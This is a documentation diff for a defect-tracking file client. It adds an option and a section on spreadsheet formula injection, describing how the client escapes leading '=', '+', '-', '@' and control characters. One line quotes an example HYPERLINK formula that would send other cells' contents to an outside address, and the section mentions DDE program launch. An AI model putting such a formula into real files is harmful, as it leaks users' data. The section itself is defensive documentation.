@@ -137,6 +137,7 @@ values        = ["open", "in_progress", "closed"]
 | `file_type`       | String | Extension of the defect file inside each project directory, including the dot (`".xlsx"`, `".xls"`, `".csv"`, `".tsv"`, `".txt"`).                                  | **Yes**          | —                  |
 | `worksheet_name`  | String | Worksheet to read. Ignored for delimited files. When omitted — or when the sheet is missing or hidden — the first**visible** sheet is used and a warning is reported. | No                     | first visible sheet |
 | `separator`       | String | Single character separating values in`.csv` / `.txt` files. `.tsv` always uses a tab.                                                                                   | For`.csv` / `.txt` | —                  |
+| `escape_formulas` | Boolean | In `.csv` / `.tsv` / `.txt` files, write a value that Excel would run as a formula with a leading `'`. See [Formula injection](#formula-injection). | No | `true` |
 
 :::warning
 `file_type` has no usable default. If it is not set, every project lookup fails with `No file_type configured for project '<name>'`.
@@ -629,6 +630,26 @@ The changed file is first written next to the original as `<defect file>.tmp` an
 :::warning
 Rewriting an `.xlsx` file with openpyxl does not preserve everything Excel can store. Charts, images, pivot tables and conditional formatting can be lost, and a formula in a cell that is written is replaced by the written value. Deleting a row does not adjust merged cells or formulas that refer to the rows below it. Keep a backup of production files, or set `readonly = true` for workbooks that contain more than a defect table.
 :::
+
+### Formula injection
+
+Anyone who can file a defect in TestBench decides what ends up in the cells. A
+title such as `=HYPERLINK("http://example.com/?"&B5,"Details")` would become a
+link in Excel that sends the content of other cells to that address. In a CSV
+file, a value can even start a program through DDE. The client therefore never
+writes a value as a formula:
+
+- **`.xlsx`** — every text value is stored as a text cell, unchanged. Excel
+  shows `=1+1` as `=1+1`, not as `2`.
+- **`.csv` / `.tsv` / `.txt`** — a value that starts with `=`, `+`, `-`, `@`, a
+  tab or a carriage return gets a leading `'`, unless it is a plain number such
+  as `-5`. Excel then shows it as text. The client removes the `'` again when it
+  reads the file, so TestBench sees the value it sent. A `'` in front of
+  anything else, such as `'quoted`, is left as it is.
+
+Set `escape_formulas = false` if another program reads the delimited file and
+must see the values exactly as sent. Only do this if the file is never opened
+in Excel. The option can also be set per project.
 
 ### Concurrent writers
 
